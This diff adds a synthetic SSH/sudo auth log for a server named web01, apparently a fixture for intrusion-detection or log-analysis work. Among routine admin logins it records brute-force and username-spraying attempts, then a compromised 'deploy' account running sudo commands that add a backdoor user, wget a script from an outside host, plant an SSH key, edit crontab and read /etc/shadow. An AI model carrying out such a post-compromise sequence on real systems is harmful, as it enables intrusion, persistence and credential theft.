@@ -1,0 +1,98 @@
+Nov 28 08:20:00 web01 sshd[1001]: Accepted publickey for maxi from 10.0.0.5 port 44943 ssh2: ED25519 SHA256:abc123
+Nov 28 08:23:00 web01 sudo:     maxi : TTY=pts/0 ; PWD=/home/maxi ; USER=root ; COMMAND=/usr/bin/apt update
+Nov 28 09:25:00 web01 sshd[1002]: Accepted publickey for maxi from 10.0.0.5 port 41582 ssh2: ED25519 SHA256:abc123
+Nov 28 09:28:00 web01 sudo:     maxi : TTY=pts/0 ; PWD=/home/maxi ; USER=root ; COMMAND=/usr/bin/apt update
+Nov 28 10:04:00 web01 sshd[1003]: Accepted publickey for maxi from 10.0.0.5 port 57559 ssh2: ED25519 SHA256:abc123
+Nov 28 10:07:00 web01 sudo:     maxi : TTY=pts/0 ; PWD=/home/maxi ; USER=root ; COMMAND=/usr/bin/apt update
+Nov 28 10:14:00 web01 sshd[1011]: Failed password for root from 203.0.113.45 port 50000 ssh2
+Nov 28 10:14:03 web01 sshd[1012]: Failed password for root from 203.0.113.45 port 50001 ssh2
+Nov 28 10:14:06 web01 sshd[1013]: Failed password for admin from 203.0.113.45 port 50002 ssh2
+Nov 28 10:14:09 web01 sshd[1014]: Failed password for root from 203.0.113.45 port 50003 ssh2
+Nov 28 10:14:12 web01 sshd[1015]: Failed password for root from 203.0.113.45 port 50004 ssh2
+Nov 28 10:14:15 web01 sshd[1016]: Failed password for admin from 203.0.113.45 port 50005 ssh2
+Nov 28 10:14:18 web01 sshd[1017]: Failed password for admin from 203.0.113.45 port 50006 ssh2
+Nov 28 10:14:21 web01 sshd[1018]: Failed password for admin from 203.0.113.45 port 50007 ssh2
+Nov 28 10:14:24 web01 sshd[1019]: Failed password for root from 203.0.113.45 port 50008 ssh2
+Nov 28 10:14:27 web01 sshd[1020]: Failed password for admin from 203.0.113.45 port 50009 ssh2
+Nov 28 10:14:30 web01 sshd[1021]: Failed password for admin from 203.0.113.45 port 50010 ssh2
+Nov 28 10:14:33 web01 sshd[1022]: Failed password for root from 203.0.113.45 port 50011 ssh2
+Nov 28 10:14:36 web01 sshd[1023]: Failed password for root from 203.0.113.45 port 50012 ssh2
+Nov 28 10:14:39 web01 sshd[1024]: Failed password for root from 203.0.113.45 port 50013 ssh2
+Nov 28 10:14:42 web01 sshd[1025]: Failed password for root from 203.0.113.45 port 50014 ssh2
+Nov 28 10:14:45 web01 sshd[1026]: Failed password for admin from 203.0.113.45 port 50015 ssh2
+Nov 28 10:14:48 web01 sshd[1027]: Failed password for root from 203.0.113.45 port 50016 ssh2
+Nov 28 10:14:51 web01 sshd[1028]: Failed password for root from 203.0.113.45 port 50017 ssh2
+Nov 28 10:14:54 web01 sshd[1029]: Failed password for root from 203.0.113.45 port 50018 ssh2
+Nov 28 10:14:57 web01 sshd[1030]: Failed password for root from 203.0.113.45 port 50019 ssh2
+Nov 28 10:15:00 web01 sshd[1031]: Failed password for admin from 203.0.113.45 port 50020 ssh2
+Nov 28 10:15:03 web01 sshd[1032]: Failed password for root from 203.0.113.45 port 50021 ssh2
+Nov 28 10:15:06 web01 sshd[1033]: Failed password for admin from 203.0.113.45 port 50022 ssh2
+Nov 28 10:15:09 web01 sshd[1034]: Failed password for root from 203.0.113.45 port 50023 ssh2
+Nov 28 10:15:12 web01 sshd[1035]: Failed password for admin from 203.0.113.45 port 50024 ssh2
+Nov 28 10:15:15 web01 sshd[1036]: Failed password for admin from 203.0.113.45 port 50025 ssh2
+Nov 28 10:15:18 web01 sshd[1037]: Failed password for root from 203.0.113.45 port 50026 ssh2
+Nov 28 10:15:21 web01 sshd[1038]: Failed password for root from 203.0.113.45 port 50027 ssh2
+Nov 28 10:15:24 web01 sshd[1039]: Failed password for admin from 203.0.113.45 port 50028 ssh2
+Nov 28 10:15:27 web01 sshd[1040]: Failed password for admin from 203.0.113.45 port 50029 ssh2
+Nov 28 10:15:30 web01 sshd[1041]: Failed password for admin from 203.0.113.45 port 50030 ssh2
+Nov 28 10:15:33 web01 sshd[1042]: Failed password for root from 203.0.113.45 port 50031 ssh2
+Nov 28 10:15:36 web01 sshd[1043]: Failed password for root from 203.0.113.45 port 50032 ssh2
+Nov 28 10:15:39 web01 sshd[1044]: Failed password for root from 203.0.113.45 port 50033 ssh2
+Nov 28 10:15:42 web01 sshd[1045]: Failed password for admin from 203.0.113.45 port 50034 ssh2
+Nov 28 10:15:45 web01 sshd[1046]: Failed password for admin from 203.0.113.45 port 50035 ssh2
+Nov 28 10:15:48 web01 sshd[1047]: Failed password for root from 203.0.113.45 port 50036 ssh2
+Nov 28 10:15:51 web01 sshd[1048]: Failed password for admin from 203.0.113.45 port 50037 ssh2
+Nov 28 10:15:54 web01 sshd[1049]: Failed password for root from 203.0.113.45 port 50038 ssh2
+Nov 28 10:15:57 web01 sshd[1050]: Failed password for admin from 203.0.113.45 port 50039 ssh2
+Nov 28 10:16:00 web01 sshd[1051]: Failed password for root from 203.0.113.45 port 50040 ssh2
+Nov 28 10:16:03 web01 sshd[1052]: Failed password for root from 203.0.113.45 port 50041 ssh2
+Nov 28 11:06:00 web01 sshd[1004]: Accepted publickey for maxi from 10.0.0.5 port 51982 ssh2: ED25519 SHA256:abc123
+Nov 28 11:09:00 web01 sudo:     maxi : TTY=pts/0 ; PWD=/home/maxi ; USER=root ; COMMAND=/usr/bin/apt update
+Nov 28 12:02:00 web01 sshd[1053]: Invalid user test from 198.51.100.23 port 40100
+Nov 28 12:02:01 web01 sshd[1054]: Failed password for invalid user test from 198.51.100.23 port 40100 ssh2
+Nov 28 12:02:07 web01 sshd[1055]: Invalid user oracle from 198.51.100.23 port 40101
+Nov 28 12:02:08 web01 sshd[1056]: Failed password for invalid user oracle from 198.51.100.23 port 40101 ssh2
+Nov 28 12:02:14 web01 sshd[1057]: Invalid user postgres from 198.51.100.23 port 40102
+Nov 28 12:02:15 web01 sshd[1058]: Failed password for invalid user postgres from 198.51.100.23 port 40102 ssh2
+Nov 28 12:02:21 web01 sshd[1059]: Invalid user ubuntu from 198.51.100.23 port 40103
+Nov 28 12:02:22 web01 sshd[1060]: Failed password for invalid user ubuntu from 198.51.100.23 port 40103 ssh2
+Nov 28 12:02:28 web01 sshd[1061]: Invalid user git from 198.51.100.23 port 40104
+Nov 28 12:02:29 web01 sshd[1062]: Failed password for invalid user git from 198.51.100.23 port 40104 ssh2
+Nov 28 12:02:35 web01 sshd[1063]: Invalid user ftpuser from 198.51.100.23 port 40105
+Nov 28 12:02:36 web01 sshd[1064]: Failed password for invalid user ftpuser from 198.51.100.23 port 40105 ssh2
+Nov 28 12:02:42 web01 sshd[1065]: Invalid user guest from 198.51.100.23 port 40106
+Nov 28 12:02:43 web01 sshd[1066]: Failed password for invalid user guest from 198.51.100.23 port 40106 ssh2
+Nov 28 12:02:49 web01 sshd[1067]: Invalid user pi from 198.51.100.23 port 40107
+Nov 28 12:02:50 web01 sshd[1068]: Failed password for invalid user pi from 198.51.100.23 port 40107 ssh2
+Nov 28 12:02:56 web01 sshd[1069]: Invalid user support from 198.51.100.23 port 40108
+Nov 28 12:02:57 web01 sshd[1070]: Failed password for invalid user support from 198.51.100.23 port 40108 ssh2
+Nov 28 12:03:03 web01 sshd[1071]: Invalid user jenkins from 198.51.100.23 port 40109
+Nov 28 12:03:04 web01 sshd[1072]: Failed password for invalid user jenkins from 198.51.100.23 port 40109 ssh2
+Nov 28 12:37:00 web01 sshd[1005]: Accepted publickey for maxi from 10.0.0.5 port 41900 ssh2: ED25519 SHA256:abc123
+Nov 28 12:40:00 web01 sudo:     maxi : TTY=pts/0 ; PWD=/home/maxi ; USER=root ; COMMAND=/usr/bin/apt update
+Nov 28 13:32:00 web01 sshd[1006]: Accepted publickey for maxi from 10.0.0.5 port 47035 ssh2: ED25519 SHA256:abc123
+Nov 28 13:35:00 web01 sudo:     maxi : TTY=pts/0 ; PWD=/home/maxi ; USER=root ; COMMAND=/usr/bin/apt update
+Nov 28 14:02:00 web01 sshd[1007]: Accepted publickey for maxi from 10.0.0.5 port 42816 ssh2: ED25519 SHA256:abc123
+Nov 28 14:05:00 web01 sudo:     maxi : TTY=pts/0 ; PWD=/home/maxi ; USER=root ; COMMAND=/usr/bin/apt update
+Nov 28 14:31:00 web01 sshd[1073]: Failed password for deploy from 192.0.2.77 port 51000 ssh2
+Nov 28 14:31:05 web01 sshd[1074]: Failed password for deploy from 192.0.2.77 port 51001 ssh2
+Nov 28 14:31:10 web01 sshd[1075]: Failed password for deploy from 192.0.2.77 port 51002 ssh2
+Nov 28 14:31:15 web01 sshd[1076]: Failed password for deploy from 192.0.2.77 port 51003 ssh2
+Nov 28 14:31:20 web01 sshd[1077]: Failed password for deploy from 192.0.2.77 port 51004 ssh2
+Nov 28 14:31:25 web01 sshd[1078]: Failed password for deploy from 192.0.2.77 port 51005 ssh2
+Nov 28 14:31:30 web01 sshd[1079]: Failed password for deploy from 192.0.2.77 port 51006 ssh2
+Nov 28 14:31:40 web01 sshd[1080]: Accepted password for deploy from 192.0.2.77 port 51010 ssh2
+Nov 28 14:33:40 web01 sudo:     deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash
+Nov 28 14:34:40 web01 sudo:     deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/useradd -m -s /bin/bash sysupdate
+Nov 28 14:35:40 web01 sudo:     deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/wget http://192.0.2.200/x.sh -O /tmp/x.sh
+Nov 28 14:36:40 web01 sudo:     deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/tee -a /root/.ssh/authorized_keys
+Nov 28 14:37:40 web01 sudo:     deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/crontab -e
+Nov 28 14:38:40 web01 sudo:     deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+Nov 28 15:27:00 web01 sshd[1008]: Accepted publickey for maxi from 10.0.0.5 port 53702 ssh2: ED25519 SHA256:abc123
+Nov 28 15:30:00 web01 sudo:     maxi : TTY=pts/0 ; PWD=/home/maxi ; USER=root ; COMMAND=/usr/bin/apt update
+Nov 28 16:04:00 web01 sshd[1009]: Accepted publickey for maxi from 10.0.0.5 port 47886 ssh2: ED25519 SHA256:abc123
+Nov 28 16:07:00 web01 sudo:     maxi : TTY=pts/0 ; PWD=/home/maxi ; USER=root ; COMMAND=/usr/bin/apt update
+Nov 28 17:05:00 web01 CRON[1082]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov 28 17:05:00 web01 sshd[1010]: Accepted publickey for maxi from 10.0.0.5 port 58056 ssh2: ED25519 SHA256:abc123
+Nov 28 17:05:00 web01 sshd[1081]: Accepted password for root from 10.0.0.9 port 41000 ssh2
+Nov 28 17:08:00 web01 sudo:     maxi : TTY=pts/0 ; PWD=/home/maxi ; USER=root ; COMMAND=/usr/bin/apt update
